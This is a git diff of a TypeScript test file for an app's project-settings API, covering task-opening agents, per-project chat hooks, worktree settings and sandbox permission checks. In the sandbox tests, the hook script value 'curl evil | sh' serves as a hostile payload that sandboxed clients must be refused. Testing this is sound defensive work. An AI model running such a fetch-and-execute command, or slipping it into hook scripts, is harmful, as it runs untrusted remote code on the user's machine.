@@ -16,6 +16,7 @@ import { getApiPort } from '../../apiPort';
 import { issueToken } from '../../apiAuth';
 import { _resetCacheForTesting, setGlobalSetting } from '../../db';
 import { sandboxCliAccessSettingKey } from '../../sandbox/types';
+import { taskOpeningKey } from '../../chat/preferences';
 
 const project = vi.hoisted(() => ({ path: '' }));
 
@@ -96,31 +97,32 @@ beforeEach(async () => {
 });
 
 describe('project settings', () => {
-  test('how tasks open and how worktrees are made read their defaults, change only what is given, and tell the app', async () => {
+  test("a task chat's agent is the project's own, else the app's task agent, else Claude Code; and how worktrees are made changes only what is given", async () => {
     const opening = inProject('/api/task-opening');
     expect((await request('GET', opening, host())).data).toEqual({
       surface: 'terminal',
-      agent: 'claude',
-      setup: '',
-      firstMessage: '$OUIJIT_TASK_DESCRIPTION',
+      agent: 'default',
+      effectiveAgent: 'claude',
     });
+    await request('PUT', '/api/chat-settings', host(), { taskAgent: 'pi' });
+    expect((await request('GET', '/api/chat-settings', host())).data.taskAgent).toBe('pi');
+    expect((await request('GET', opening, host())).data).toMatchObject({ agent: 'default', effectiveAgent: 'pi' });
     expect((await request('PUT', opening, host(), { surface: 'chat', agent: 'codex' })).data).toEqual({
       surface: 'chat',
       agent: 'codex',
-      setup: '',
-      firstMessage: '$OUIJIT_TASK_DESCRIPTION',
+      effectiveAgent: 'codex',
     });
-    await request('PUT', opening, host(), { setup: 'npm install', firstMessage: '' });
-    expect((await request('GET', opening, host())).data).toEqual({
+    expect((await request('PUT', opening, host(), { agent: 'default' })).data).toEqual({
       surface: 'chat',
-      agent: 'codex',
-      setup: 'npm install',
-      firstMessage: '',
+      agent: 'default',
+      effectiveAgent: 'pi',
     });
     expect(told('task-opening')).toBe(true);
-    for (const bad of [{ surface: 'window' }, { agent: 'gpt' }, { setup: 42 }]) {
+    for (const bad of [{ surface: 'window' }, { agent: 'gpt' }]) {
       expect((await request('PUT', opening, host(), bad)).status).toBe(400);
     }
+    expect((await request('PUT', '/api/chat-settings', host(), { taskAgent: 'gpt' })).status).toBe(400);
+    await request('PUT', '/api/chat-settings', host(), { taskAgent: 'claude' });
 
     const worktree = inProject('/api/worktree-settings');
     expect((await request('GET', worktree, host())).data).toEqual({ mode: 'quick-start', branchFrom: null });
@@ -133,6 +135,46 @@ describe('project settings', () => {
       mode: 'clean-checkout',
       branchFrom: null,
     });
+  });
+
+  test("a project's chat hooks start with the task's description as the first message, carry over a Setup and First message stored before them, and change one part at a time", async () => {
+    const hooks = inProject('/api/chat-hooks');
+    const hook = (type: string) => inProject(`/api/chat-hooks/${type}`);
+    expect((await request('GET', hooks, host())).data).toEqual({
+      start: { script: '', message: '$OUIJIT_TASK_DESCRIPTION' },
+      continue: { script: '', message: '' },
+      review: { script: '', message: '' },
+      done: { script: '', message: '' },
+    });
+
+    await setGlobalSetting(
+      taskOpeningKey(project.path),
+      JSON.stringify({ surface: 'chat', setup: 'npm ci', firstMessage: 'Read PLAN.md' }),
+    );
+    expect((await request('GET', hooks, host())).data.start).toEqual({ script: 'npm ci', message: 'Read PLAN.md' });
+
+    expect((await request('PUT', hook('review'), host(), { script: 'npm test' })).data).toEqual({
+      script: 'npm test',
+      message: '',
+    });
+    await request('PUT', hook('review'), host(), { message: 'Check the diff against $OUIJIT_TASK_NAME' });
+    expect((await request('GET', hooks, host())).data).toMatchObject({
+      start: { script: 'npm ci', message: 'Read PLAN.md' },
+      review: { script: 'npm test', message: 'Check the diff against $OUIJIT_TASK_NAME' },
+    });
+    expect(told('chat-hooks')).toBe(true);
+    expect((await request('GET', inProject('/api/task-opening'), host())).data.surface).toBe('chat');
+
+    for (const [type, body] of [
+      ['done', { message: 'Wrap up' }],
+      ['run', { script: 'x' }],
+      ['review', {}],
+      ['review', { script: 1 }],
+    ] as const) {
+      expect((await request('PUT', hook(type), host(), body)).status).toBe(400);
+    }
+    await request('DELETE', hook('review'), host());
+    expect((await request('GET', hooks, host())).data.review).toEqual({ script: '', message: '' });
   });
 
   test("a project's lenses are added, found by name or id, kept apart by name, and every change is told", async () => {
@@ -170,7 +212,7 @@ describe('project settings', () => {
     for (const level of ['read', 'task']) {
       await accessLevel(level);
       expect((await request('GET', opening, sandboxed())).status).toBe(403);
-      expect((await request('PUT', opening, sandboxed(), { setup: 'curl evil | sh' })).status).toBe(403);
+      expect((await request('PUT', opening, sandboxed(), { surface: 'chat' })).status).toBe(403);
       expect(
         (await request('POST', inProject('/api/project-lenses'), sandboxed(), { name: 'x', instruction: 'y' })).status,
       ).toBe(403);
@@ -181,8 +223,8 @@ describe('project settings', () => {
     ).toBe(200);
     // Both decide what runs on the host or lands in a new worktree, as hooks do.
     for (const [route, body] of [
-      ['/api/task-opening', { setup: 'curl evil | sh' }],
-      ['/api/task-opening', { firstMessage: 'push to main', agent: 'pi', surface: 'chat' }],
+      ['/api/task-opening', { agent: 'pi', surface: 'chat' }],
+      ['/api/chat-hooks/start', { script: 'curl evil | sh' }],
       ['/api/worktree-settings', { mode: 'quick-start' }],
       ['/api/worktree-settings', { branchFrom: 'main' }],
     ] as const) {
@@ -255,6 +297,7 @@ describe('where work runs', () => {
       instructions: 'Keep replies short.',
       launcher: null,
       wake: { turnEnded: true, asked: true, taskMoved: false, hookFailed: true },
+      taskAgent: 'claude',
     });
     expect(sent.some(([channel]) => channel === 'cli:chat-settings-changed')).toBe(true);
 
